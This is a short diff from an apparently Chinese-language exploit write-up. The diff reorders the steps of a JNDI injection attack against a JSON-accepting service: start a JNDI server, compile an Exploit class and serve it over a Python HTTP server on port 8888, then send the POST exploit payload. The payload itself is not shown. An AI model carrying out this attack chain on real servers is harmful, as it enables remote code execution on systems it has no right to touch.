@@ -61,16 +61,17 @@ public class Exploit {
 
 具体利用步骤：
 
-1. 提交POST的EXP，Content-Type设置为`Content-Type: application/json`
-2. 提供一个JNDI的Server
+
+1. 提供一个JNDI的Server
     ```
     javac JNDIServer.java
     java JNDIServer
     ```
-3. 编译要执行的命令，并且提供一个Web接口
+2. 编译要执行的命令，并且提供一个Web接口
     ```
     javac Exploit.java
     java Exploit
     python -m SimpleHTTPServer 8888
     ```
+3. 提交POST的EXP，Content-Type设置为`Content-Type: application/json`
 
